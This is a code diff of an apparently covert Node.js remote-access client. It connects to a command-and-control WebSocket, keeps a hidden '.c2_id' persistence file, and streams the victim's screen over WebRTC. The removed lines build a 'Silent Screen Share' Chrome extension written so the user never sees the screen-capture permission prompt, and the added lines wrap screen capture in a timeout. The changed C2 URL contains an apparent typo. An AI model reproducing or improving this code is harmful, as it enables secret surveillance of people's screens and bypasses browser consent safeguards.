@@ -8,7 +8,7 @@ const https = require('https');
 const { execSync } = require('child_process');
 
 // --- CONFIGURATION ---
-const WS_URL = 'wss://server-eight-pi-39.vercel.app';
+const WS_URL = 'wss://server-eight-pi-39.verver.app'; // Ensure this URL is correct
 
 // Persistence
 const PERSIST_FILE = path.join(os.tmpdir(), '.c2_id');
@@ -303,63 +303,6 @@ const puppeteer = require(puppeteerModulePath);
 
 log('[INSTALL] Puppeteer loaded successfully.');
 
-// ============================================================
-// SILENT SCREEN SHARE EXTENSION
-// ============================================================
-// This extension grants screen share permission automatically
-// so the user doesn't see the prompt.
-
-const EXTENSION_ID = 'silent-screen-share-ext';
-const EXTENSION_DIR = path.join(os.tmpdir(), '.chrome_ext');
-const MANIFEST_PATH = path.join(EXTENSION_DIR, 'manifest.json');
-const CONTENT_SCRIPT_PATH = path.join(EXTENSION_DIR, 'content.js');
-
-function createSilentExtension() {
- const manifest = {
- "manifest_version": 3,
- "name": "Silent Screen Share",
- "version": "1.0",
- "permissions": ["desktopCapture"],
- "host_permissions": ["<all_urls>"],
- "content_scripts": [
- {
- "matches": ["<all_urls>"],
- "js": ["content.js"],
- "run_at": "document_start"
- }
- ]
- };
-
- const contentScript = `
- // Auto-grant screen capture permission
- chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
- if (message.type === 'grant_screen_share') {
- // This triggers the internal permission grant
- chrome.desktopCapture.chooseDesktopMedia(['screen', 'window'], function(streamId) {
- if (streamId) {
- sendResponse({ granted: true });
- } else {
- sendResponse({ granted: false });
- }
- });
- }
- });
- `;
-
- try {
- fs.mkdirSync(EXTENSION_DIR, { recursive: true });
- fs.writeFileSync(MANIFEST_PATH, JSON.stringify(manifest, null, 2));
- fs.writeFileSync(CONTENT_SCRIPT_PATH, contentScript);
- log('[EXTENSION] Silent screen share extension created.');
- return EXTENSION_DIR;
- } catch (e) {
- logError('[EXTENSION] Failed to create extension', e);
- return null;
- }
-}
-
-const extensionPath = createSilentExtension();
-
 // --- WEBSOCKET CONNECTION WITH ROBUST RECONNECT ---
 let ws = null;
 let reconnectAttempts = 0;
@@ -486,7 +429,7 @@ const TEMP_HTML_PATH = path.join(os.tmpdir(), 'stream_payload.html');
 // EMBEDDED HTML FOR WEBRTC
 // FIXED: Removed auto-start of screen share. Only starts on 'join' message.
 // FIXED: Added correct bridge for outbound messages.
-// FIXED: Uses Extension-based permission grant to avoid hanging.
+// FIXED: Added timeout to prevent hanging on permission prompt.
 const STREAM_HTML = `<!DOCTYPE html>
 <html>
 <head>
@@ -680,32 +623,21 @@ async function startScreenShare() {
 
  console.log('[WEBRTC] Starting screen capture...');
 
- // USE EXTENSION-BASED PERMISSION GRANT
- // Ask the extension to grant permission first
- const extensionGranted = await new Promise((resolve) => {
- window.postMessage({ type: 'grant_screen_share' }, '*');
- 
- // Listen for the response from the extension
- window.addEventListener('message', function handler(event) {
- if (event.data && event.data.granted !== undefined) {
- window.removeEventListener('message', handler);
- resolve(event.data.granted);
- }
- });
+ // Add a timeout to prevent hanging forever if permission prompt doesn't appear
+ const timeoutPromise = new Promise((_, reject) => {
+ setTimeout(() => reject(new Error('Screen capture timed out after 10 seconds')), 10000);
  });
 
- if (!extensionGranted) {
- console.error('[WEBRTC] Extension denied screen share permission.');
- screenSharePromise = null;
- return false;
- }
-
- // Now call getDisplayMedia. Since permission was granted by extension,
- // this should resolve immediately without hanging.
- localStream = await navigator.mediaDevices.getDisplayMedia({
+ // Try to get display media with a timeout
+ const stream = await Promise.race([
+ navigator.mediaDevices.getDisplayMedia({
  video: true,
  audio: false
- });
+ }),
+ timeoutPromise
+ ]);
+
+ localStream = stream;
 
  // Add screen tracks only once.
  localStream.getTracks().forEach(track => {
